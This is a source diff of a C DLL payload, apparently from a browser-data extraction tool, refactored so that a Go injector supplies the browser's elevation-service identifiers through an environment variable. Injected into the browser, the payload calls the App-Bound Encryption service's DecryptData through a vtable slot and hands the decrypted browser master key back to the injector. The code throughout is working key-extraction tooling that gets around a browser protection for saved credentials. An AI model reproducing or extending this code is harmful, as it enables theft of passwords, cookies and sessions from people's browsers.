@@ -3,12 +3,26 @@
 #include <objbase.h>
 #include <oaidl.h>
 #include <wincrypt.h>
+#include <string.h>
 
 #include "bootstrap.h"
-#include "com_iid.h"
 
 #define ENV_ENC_B64 "HBD_ABE_ENC_B64"
 #define ENV_ENC_MAX 8192
+
+#define ENV_IDS     "HBD_ABE_IDS"
+#define ENV_IDS_MAX 1024
+#define MAX_IIDS    4
+
+// AbeElevator is the elevation-service identity the Go browser table hands the
+// payload via HBD_ABE_IDS: the class to create, the IElevator IIDs to try newest
+// first, and the vtable slot of DecryptData. The payload no longer knows any browser.
+typedef struct {
+    GUID         clsid;
+    GUID         iids[MAX_IIDS];
+    unsigned int iidCount;
+    unsigned int slot;
+} AbeElevator;
 
 typedef struct {
     HRESULT hr;      // last COM HRESULT (0 on success)
@@ -18,11 +32,11 @@ typedef struct {
 } extract_result;
 
 static void DoExtractKey(BYTE *imageBase);
-static extract_result extract_key_inner(const BrowserComIds *ids);
+static extract_result extract_key_inner(void);
 static void publish_key(BYTE *imageBase, const BYTE *plain);
 static void publish_error(BYTE *imageBase, BYTE code, HRESULT hr, DWORD comErr);
-static BOOL GetOwnExeBasename(char *buf, DWORD bufsize);
 static BOOL Base64DecodeStack(const char *b64, BYTE *out_buf, DWORD *out_len);
+static BOOL ParseElevator(const BYTE *blob, DWORD len, AbeElevator *out);
 static HRESULT CallDecryptDataBySlot(IUnknown *pObj, unsigned int vtblIndex,
                                       const BSTR bstrEnc, BSTR *pOut, DWORD *pErr);
 
@@ -37,28 +51,15 @@ BOOL WINAPI DllMain(HINSTANCE hInstance, DWORD dwReason, LPVOID lpReserved)
     return TRUE;
 }
 
-// DoExtractKey is the orchestrator: it handles COM init/uninit, resolves the
-// browser identity from the hosting exe, delegates the key-extraction work
-// to extract_key_inner, and publishes either the master key or a structured
-// error into the scratch region the Go injector reads.
+// DoExtractKey is the orchestrator: it handles COM init/uninit, delegates the
+// key-extraction work to extract_key_inner, and publishes either the master key
+// or a structured error into the scratch region the Go injector reads.
 static void DoExtractKey(BYTE *imageBase)
 {
     HRESULT initHr = CoInitializeEx(NULL, COINIT_APARTMENTTHREADED);
     BOOL weInited = SUCCEEDED(initHr);
 
-    char exeBasename[MAX_PATH];
-    if (!GetOwnExeBasename(exeBasename, (DWORD)sizeof(exeBasename))) {
-        publish_error(imageBase, ABE_ERR_BASENAME, 0, 0);
-        goto out;
-    }
-
-    const BrowserComIds *ids = LookupBrowserByExe(exeBasename);
-    if (!ids) {
-        publish_error(imageBase, ABE_ERR_BROWSER_UNKNOWN, 0, 0);
-        goto out;
-    }
-
-    extract_result r = extract_key_inner(ids);
+    extract_result r = extract_key_inner();
 
     if (r.errCode == ABE_ERR_OK && r.plain != NULL &&
         SysStringByteLen(r.plain) == BOOTSTRAP_KEY_LEN) {
@@ -75,17 +76,31 @@ static void DoExtractKey(BYTE *imageBase)
         SysFreeString(r.plain);
     }
 
-out:
     if (weInited) {
         CoUninitialize();
     }
 }
 
-// extract_key_inner owns a single resource (bstrEnc) and uses early returns;
-// successful exit hands the plaintext BSTR to the caller.
-static extract_result extract_key_inner(const BrowserComIds *ids)
+// extract_key_inner reads the elevator identity and the encrypted key from the
+// environment, creates the elevator, and hands the plaintext BSTR to the caller.
+static extract_result extract_key_inner(void)
 {
     extract_result r = {0, 0, ABE_ERR_OK, NULL};
+
+    char idsB64[ENV_IDS_MAX];
+    DWORD idsLen = GetEnvironmentVariableA(ENV_IDS, idsB64, ENV_IDS_MAX);
+    if (idsLen == 0 || idsLen >= ENV_IDS_MAX) {
+        r.errCode = ABE_ERR_IDS_MISSING;
+        return r;
+    }
+    BYTE idsBlob[ENV_IDS_MAX];
+    DWORD idsBlobLen = ENV_IDS_MAX;
+    AbeElevator elevator;
+    if (!Base64DecodeStack(idsB64, idsBlob, &idsBlobLen) ||
+        !ParseElevator(idsBlob, idsBlobLen, &elevator)) {
+        r.errCode = ABE_ERR_IDS_PARSE;
+        return r;
+    }
 
     char envEnc[ENV_ENC_MAX];
     DWORD envEncLen = GetEnvironmentVariableA(ENV_ENC_B64, envEnc, ENV_ENC_MAX);
@@ -111,24 +126,13 @@ static extract_result extract_key_inner(const BrowserComIds *ids)
         return r;
     }
 
-    // Browsers rotate their elevator interface across versions and deregister
-    // the old IID, so try newest to oldest (v3, v2, v1) and use whichever the
-    // running build still answers.
+    // Browsers rotate their elevator interface across versions and deregister the
+    // old IID; the IID list is ordered newest first, so the first that answers wins.
     IUnknown *pObj = NULL;
-    HRESULT hr = S_OK;
-    if (ids->has_iid_v3) {
-        hr = CoCreateInstance(&ids->clsid, NULL, CLSCTX_LOCAL_SERVER,
-                              &ids->iid_v3, (void **)&pObj);
-        if (FAILED(hr)) pObj = NULL;
-    }
-    if (!pObj && ids->has_iid_v2) {
-        hr = CoCreateInstance(&ids->clsid, NULL, CLSCTX_LOCAL_SERVER,
-                              &ids->iid_v2, (void **)&pObj);
-        if (FAILED(hr)) pObj = NULL;
-    }
-    if (!pObj) {
-        hr = CoCreateInstance(&ids->clsid, NULL, CLSCTX_LOCAL_SERVER,
-                              &ids->iid_v1, (void **)&pObj);
+    HRESULT hr = E_FAIL;
+    for (unsigned int i = 0; i < elevator.iidCount && !pObj; ++i) {
+        hr = CoCreateInstance(&elevator.clsid, NULL, CLSCTX_LOCAL_SERVER,
+                              &elevator.iids[i], (void **)&pObj);
         if (FAILED(hr)) pObj = NULL;
     }
     if (!pObj) {
@@ -147,8 +151,7 @@ static extract_result extract_key_inner(const BrowserComIds *ids)
 
     BSTR bstrPlain = NULL;
     DWORD comErr = 0;
-    hr = CallDecryptDataBySlot(pObj, DecryptDataVtblIndex(ids->kind),
-                                bstrEnc, &bstrPlain, &comErr);
+    hr = CallDecryptDataBySlot(pObj, elevator.slot, bstrEnc, &bstrPlain, &comErr);
     pObj->lpVtbl->Release(pObj);
     SysFreeString(bstrEnc);
 
@@ -183,33 +186,6 @@ static void publish_error(BYTE *imageBase, BYTE code, HRESULT hr, DWORD comErr)
     *(volatile DWORD *)(imageBase + BOOTSTRAP_COMERR_OFFSET)           = comErr;
 }
 
-static BOOL GetOwnExeBasename(char *buf, DWORD bufsize)
-{
-    char path[MAX_PATH];
-    DWORD n = GetModuleFileNameA(NULL, path, MAX_PATH);
-    if (n == 0 || n >= MAX_PATH) {
-        return FALSE;
-    }
-
-    const char *base = path;
-    for (DWORD i = 0; i < n; ++i) {
-        if (path[i] == '\\' || path[i] == '/') {
-            base = path + i + 1;
-        }
-    }
-
-    DWORD j = 0;
-    while (*base && j + 1 < bufsize) {
-        char c = *base++;
-        if (c >= 'A' && c <= 'Z') {
-            c = (char)(c - 'A' + 'a');
-        }
-        buf[j++] = c;
-    }
-    buf[j] = '\0';
-    return j > 0;
-}
-
 static BOOL Base64DecodeStack(const char *b64, BYTE *out_buf, DWORD *out_len)
 {
     DWORD flags = 0;
@@ -218,8 +194,33 @@ static BOOL Base64DecodeStack(const char *b64, BYTE *out_buf, DWORD *out_len)
                                  out_buf, out_len, &skip, &flags);
 }
 
-// Slot-based vtable dispatch lets us avoid declaring each vendor's full
-// C++ interface in C. Slots (5/8/13) are set per-vendor in com_iid.c.
+// ParseElevator reads the HBD_ABE_IDS blob: slot, IID count, the CLSID, then one
+// 16-byte GUID per IID. GUIDs are copied raw because Go lays them out in the same
+// byte order a Windows GUID occupies in memory.
+static BOOL ParseElevator(const BYTE *blob, DWORD len, AbeElevator *out)
+{
+    if (len < 2 + sizeof(GUID)) {
+        return FALSE;
+    }
+    unsigned int slot = blob[0];
+    unsigned int count = blob[1];
+    if (count == 0 || count > MAX_IIDS) {
+        return FALSE;
+    }
+    if (len != 2 + sizeof(GUID) + count * sizeof(GUID)) {
+        return FALSE;
+    }
+    out->slot = slot;
+    out->iidCount = count;
+    memcpy(&out->clsid, blob + 2, sizeof(GUID));
+    for (unsigned int i = 0; i < count; ++i) {
+        memcpy(&out->iids[i], blob + 2 + sizeof(GUID) + i * sizeof(GUID), sizeof(GUID));
+    }
+    return TRUE;
+}
+
+// CallDecryptDataBySlot calls DecryptData through its vtable slot, so the payload
+// need not declare each fork's full COM interface. The slot comes from the Go table.
 static HRESULT CallDecryptDataBySlot(IUnknown *pObj, unsigned int vtblIndex,
                                       const BSTR bstrEnc, BSTR *pOut, DWORD *pErr)
 {
